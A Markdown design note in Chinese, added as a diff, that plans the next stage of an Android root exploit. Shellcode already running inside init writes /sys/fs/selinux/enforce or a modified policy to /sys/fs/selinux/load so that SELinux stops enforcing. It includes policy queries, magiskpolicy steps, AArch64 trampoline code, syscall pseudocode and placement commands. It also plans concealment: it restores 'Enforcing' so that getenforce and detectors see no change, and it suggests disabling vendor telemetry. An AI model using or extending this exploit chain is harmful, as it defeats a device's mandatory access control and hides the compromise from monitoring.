@@ -1,0 +1,210 @@
+# 下一道门：从 **init 域**用 `load_policy` 改动静策略（不装模块）
+
+> 状态：**设计 + 脚手架，未经真机验证**。v6 的 `uid=0 / u:r:shell:s0` 实测结论不变。
+> 这份文档只解决一个问题：在 `CONFIG_MODULE_SIG_FORCE=y`、`CFI_CLANG`、`SHADOW_CALL_STACK`、
+> `USER_NS=n`、GhostLock 几何判死的前提下，还有没有一条**不需要内核任意写**的路能把
+> SELinux 从"拦我"变成"只记日志"。答案只有一个候选：`/sys/fs/selinux/load`。
+
+---
+
+## 1. 为什么这条路是唯一自洽的
+
+页缓存写原语（DirtyFrag）改的是**文件页**。内核的 SELinux 状态不在任何文件页里：
+
+| 想改的东西 | 位置 | 本机能碰到吗 |
+|---|---|---|
+| `selinux_state.enforcing` | `.data..ro_after_init` / 全局数据 | ❌ 非文件页，页缓存原语够不到 |
+| 内核 `.text`（patch `avc_has_perm`） | 只读代码段 | ❌ 同上 |
+| `sig_enforce` | 全局数据 | ❌ 同上 |
+| `policydb` / permissive_map | 内核堆（policy blob 的副本） | ❌ 堆 + randomize_layout |
+
+**结论：DFRoot / DirtyPipe-Android / DFReroot 全部必须先拿到"内核态执行"（LKM），
+而本机拿不到 LKM。** 所以任何"改内核内存"的方案在这台机器上都是死路，
+剩下的唯一入口是 **SELinux 自己提供的合法接口**：
+
+```
+写 /sys/fs/selinux/load  →  需要调用方的域拥有 kernel:security load_policy
+```
+
+AOSP 对它的约束是 `neverallow { domain -init -recovery } kernel:security load_policy;`
+——**例外名单里的 `init` 才是被 allow 的那个**（init 在 `selinux_initialize()` 里就是这么加载策略的）。
+→ 本机已实测确认，见 §2 实测结果。
+而我们的 shellcode **本来就跑在 `u:r:init:s0` 里**（`gettid()==1` 那段）。
+
+⚠️ 同理还有 `setenforce`：AOSP 也把它留给 init（新版策略里权限名可能是 **`setstat`** 而不是
+`setenforce`）。**诊断报告里 "无 SELINUX_DEVELOP / 策略无 setenforce" 这条结论是站在
+`u:r:shell:s0` 测出来的（见 `docs/log_evidence.txt` L40–45），属于无效测试。**
+
+## 2. 先做验证，再写一行 shellcode（全部离线/PC 侧，5 分钟）
+
+用仓库已有的 `precompiled_sepolicy` / `plat_sepolicy.cil` / `vendor_sepolicy.cil`。
+
+```sh
+# (a) init 到底有没有 security 权限？注意别只 grep setenforce
+docker run --rm -it setools sesearch -A -s init -t kernel -c security precompiled_sepolicy
+#   期望看到 { load_policy setenforce setstat ... }；空 = 这条路结束，回到报告原结论
+
+# (b) 写 selinuxfs 节点的 file 权限（load_policy 检查通过还要能 open/write 那个文件）
+docker run --rm -it setools sesearch -A -s init -t selinuxfs -c file precompiled_sepolicy
+
+# (c) 参考：谁能 module_load（说明为什么必须 vendor_modprobe，我们不用它）
+docker run --rm -it setools sesearch -A -c security -p load_policy precompiled_sepolicy
+
+# CIL 文本兜底（无 setools 时，但注意 neverallow/dontaudit 不进二进制，会漏判）
+grep -nE 'kernel:security' plat_sepolicy.cil vendor_sepolicy.cil | head -30
+```
+
+### 实测结果（2026-12-28，合并策略 dump：`platform:seapp_contexts,exempt_marker_prop,coredomain,appdomain_debug` 等 17872 条）
+
+```
+(allow init kernel (security (setenforce setstat load_policy compute_create compute_member check_context ... policyload compat_unknown)))
+(allow init selinuxfs (file (write getattr append map open read)))
+(allow kernel selinuxfs (file (write getattr append map open read)))
+(allow recovery selinuxfs (file (write getattr append map open read)))
+```
+
+**判定：**
+
+| (a) `init kernel:security` | (b) `init selinuxfs:file` | 结论 |
+|---|---|---|
+| ✅ `setenforce setstat load_policy` | ✅ `write open` | **成立，而且比预想的简单得多** |
+
+⚠️ 修正本文早先的两处假设：
+
+1. **不需要 magiskpolicy、不需要策略 blob**：`init` 有 `setenforce` **且**能写
+   `selinuxfs:file`，所以**两个系统调用**就能全局 permissive（Tier-1，`exploit/load.S`）。
+2. **`CONFIG_SECURITY_SELINUX_DEVELOP=n` 不影响这件事**：`/sys/fs/selinux/enforce` 的
+   读/写门是 **`selinuxfs:file {read,write}`** + `kernel:security setenforce`，与 DEVELOP
+   无关（DEVELOP 只决定结构体首成员是不是 `enforcing`、以及 `initialized` 的 permissive 语义 ——
+   那是 `selinux_state` 直接改内存那条路的坑，不是 selinuxfs 这条）。
+   → 也解释了 v6 里 `getenforce` 为什么报 "Invalid argument"：**`shell` 域读
+   `/sys/fs/selinux/enforce` 是 EACCES**，libselinux 拿不到值就报这个错，
+   根本不是"策略里没有 setenforce"。
+
+**Tier-2（更好的终态）**：`init` 同时有 `load_policy` → 可以先 load 一份只让
+`shell` 域 permissive 的策略，**再把 enforce 写回 "1"**：`getenforce` 继续显示
+`Enforcing`，但你的域已经免检（`shell` 能读 enforce 前本来就报 EACCES，检测方同理）。
+动静比全局 permissive 小得多。见 `exploit/load_policy.S` + `tools/mkpolicy.sh`。
+
+**尺寸现实**：Tier-1 只需 2 个系统调用（`load.S` 72B），塞得进 `region+0x00..0x8f`。
+Tier-2 若用 `mmap` 方案，别再加 8 字节长度头（会撑爆 144B），把 `p_np` 从
+`/data/local/tmp/d/np` 换成 `/data/local/tmp/d/p` 省 1 字节即可，或干脆在 init 里
+用 `lseek(fd,0,SEEK_END)` 取长度。
+
+> 顺带（与本项目无关但值得记一笔）：合并策略里有一批 **Honor/Harool 遗留 permissive 域**
+> —— `efoid_bg_1_0 .. 1_3`、`efnat_fuse`、`efoid_bg_2_0` 等。这些是华为系 CIL 的残留，
+> entrypoint 二进制在本固件上大多不存在；如果以后想省掉 load_policy，可以先
+> `sesearch -A -s efoid_bg_1_0` 看看入口文件是否真的存在。
+
+## 3. Tier-2：PC 侧造一份改动过的策略（Tier-1 不需要这一节）
+
+```sh
+# 1) 取当前生效策略（任一种）
+adb shell 'dd if=/sys/fs/selinux/policy' > live_policy      # 需要已有的 uid=0 shell
+#   或者用固件里解出来的 precompiled_sepolicy（注意必须与**运行中**那份同源）
+
+# 2) 注入规则（默认最小集，--permissive 可整体放开 shell）
+./tools/mkpolicy.sh live_policy new_policy
+#   内部就是 magiskpolicy --f live_policy --save new_policy ... 见 tools/policy.rules
+
+# 3) 加 8 字节小端长度头（让 payload 从 mmap 头部直接读到精确长度，省一个 lseek）
+python3 - <<'PY'
+import struct, pathlib
+b = pathlib.Path("new_policy").read_bytes()
+pathlib.Path("new_policy.sized").write_bytes(struct.pack("<Q", len(b)) + b)
+print(hex(len(b)))
+PY
+```
+
+放置位置：**必须在触发前就位**，且要能被 init 读到、被 App 写过。
+推荐 `/data/local/tmp/d/np`（`d` 由 v6 payload 的 `mkdirat` 创建，root:root 0755）。
+
+```sh
+adb push new_policy.sized /data/local/tmp/d/np    # 纯 adb 路线
+# 或 MT Root 触发一次 v6 拿到 root shell 后：写文件 → 重启（/dev/df 每 boot 一次性）→ 触发 v7
+```
+
+> 用 `/data/adb/` 前先 `ls -Zd /data/adb`：多数固件上它是 `system_file` 而非
+> `shell_data_file`，规则集不一样，别照抄 KernelSU 的习惯。
+
+## 4. init 窗口里的动作序列（Tier-1 = `exploit/load.S`，Tier-2 = `exploit/load_policy.S`）
+
+`payload.S` 的 464B 区域被上游 host 定死为 `0x1d0`，**没有空间塞新代码**
+（尾部 8B 会被 host 覆写照成 `0x1d0-0x90=312B` 的预算）。所以把"额外的 144 字节"
+从**区域头部的死数据**里拿回来：
+
+```
+region+0x00 .. 0x8f   ← 上游死常量（/dev/df、u:r:vendor_modprobe:s0、/vendor/bin/insmod
+                        等字面量；我们的 v6 payload 用的是自己那份字符串，从没有引用这里）
+                        ★ v7 把它换成 load.o 的代码
+region+0x90 ..        ← host 的跳转落点（entry），保持不动 = v6 现状
+```
+
+`build.sh` 的 `PREFIX_LEN` 从 `0x90` 改成 `0`，按 `load.bin(补齐到0x90) + code.bin` 拼接；
+code 侧只需三条指令找到它：
+
+```asm
+    adr  x8, .              // = region+0x90（本条指令地址）
+    sub  x8, x8, #0x90      // = region+0x00 = load.o 入口
+    blr  x8                 // 返回后继续 v6 流程
+```
+
+`load.o` 要做的（全部只用 x0–x12，**绝不能碰 x19–x30 与 sp**，因为我们寄生在 init 的
+`basic_ostream::sentry` ctor 里）：
+
+```c
+int  f = openat(AT_FDCWD, "/data/local/tmp/d/np", O_RDONLY);
+int  l = openat(AT_FDCWD, "/sys/fs/selinux/load", O_WRONLY);   // 需要 init 的写允许
+void *p = mmap(NULL, n_from_header, PROT_READ, MAP_PRIVATE, f, 0);   // MAP_PRIVATE=0x02
+write(l, (char *)p + 8, n_from_header);     // 跳过长度头；一次 write 必须给完整 blob
+// 不做 munmap（省代码量；约 1–2MB 私有映射永久留在 PID 1，重启消失）
+```
+
+关键点：
+- `sel_write_load` 走 `simple_transaction_get()` → **一次 `write()` 必须携带完整 blob**，
+  所以用 `mmap` 而不是 read 循环；长度从头部 8 字节读，零 `lseek`。
+- kernel 4.15 之后**没有**最大策略长度限制，2MB 量级没问题。
+- 加载新策略后 **SID 表不变、规则表替换**，`shell`/`untrusted_app` 的数字 type 不变
+  （magiskpolicy 只加 allow 边），已运行的进程在下次权限计算即生效（AVC 按 seq 失效）。
+- 长度头/映射长度/文件三者任何一环错位 → 加载失败，内核**保留原策略**，不会变砖。
+
+## 5. 风险与回滚（必须先读）
+
+| 风险 | 说明 | 缓解 |
+|---|---|---|
+| **PID 1 被打死** | `load_policy` 持写锁期间若 oops/阻塞，init 主线程（tid==1，正是我们占着的那条）挂掉 → 整机重启或卡死 | 只在 init 窗口做 `openat/mmap/write` 三件事，**不 mmap `/sys`、不等待、不 `fsync`**；任何 fd<0 直接跳到 v6 原逻辑 |
+| `write` -1/EINVAL/E2BIG | blob 长度不对 / 与运行策略同源校验失败 | 先 `dd` 校验头部 `len` 与 `sizeof` 一致；失败即等同没做 |
+| **CTS/VBMeta 完整性检查** | 有些固件/MDM 会比对 `/sys/fs/selinux/policy` 的哈希，改动后触发告警 | 本机无 MDM 可接受；别在这台机器登录企业账号 |
+| 规则写太宽 | `allow shell system_data_file:file *` 之类 | 见 `tools/policy.rules` 的最小集；用完就 reboot |
+| 荣耀侧遥测 | MagicOS 有可能把 avc 事件外传（**待验证**，我没在本固件确认） | 用前 `pm disable-user --user 0 <updater/telemetry>` 或直接关 WiFi |
+| 反复加载策略 / 全局 permissive | Tier-1 期间设备上**任何** app 都能借道提权 | 用完立刻重启；要长期用就走 Tier-2（写完 enforce 回 "1"） |
+
+回滚：**重启即可**。策略写的是内核内存副本，分区一个字节都没动（这是这条路的最大优点——
+比刷 boot / 装模块的安全边界好得多）。
+
+## 6. 验收清单（做完这些才算通）
+
+```sh
+getenforce                                  # Tier-1 应输出 Permissive；Tier-2 故意保持 Enforcing
+id -Z                                       # u:r:shell:s0（域没变，正常）
+cat /proc/self/status | grep -i nodetect    # 无意义，跳过
+ls -l /data/data/                           # ★ 真判据：以前必 EACCES
+rm -f /dev/df && ls /dev/df                 # ★ dac_override 生效吗（v6 里这条被拒）
+logcat -d | grep 'avc:.*permissive=1' | tail # 出现即 MAC 已被降级为记录
+ls -la /data/local/tmp/d/                   # 能建/能写 = shell_data_file 规则到位
+```
+
+- **`rm /dev/df` 成功**（v6 的 signature failure）
+- **`ls /data/data/` 有输出**
+- **`avc: ... permissive=1`**（Tier-1 一定出现；Tier-2 只在 shell 域出现）
+
+三条齐了就是成了；一条没有就是 §2 的 (a)/(b) 判定错了，别再往下投入。
+
+## 7. 如果通了，下一步（按顺序）
+
+1. 在 `tools/policy.rules` 补 `allow shell shell_exec file entrypoint;`（跑 /data 下的 ss
+   h 相关 helper 需要）、`allow shell devpts:chr_file rw_file_perms;`（pty）；
+2. KernelSU 仍然不可能（`MODULE_SIG_FORCE=y`）。想要"模块生态"就去 **APatch 的 eBPF** 或
+   `load_policy` 之后 `allow shell self:capability sys_module` + 自己带**签名**？不可能 → 放弃；
+3. 每次开机要重新触发（`/dev/df` + 页缓存），把 `rish_root.sh --status` 做成 Shizuku 启动项
+   就是事实上的"持久化"，与 DFReroot 的 `packages.xml` 注入相比风险低一个数量级。
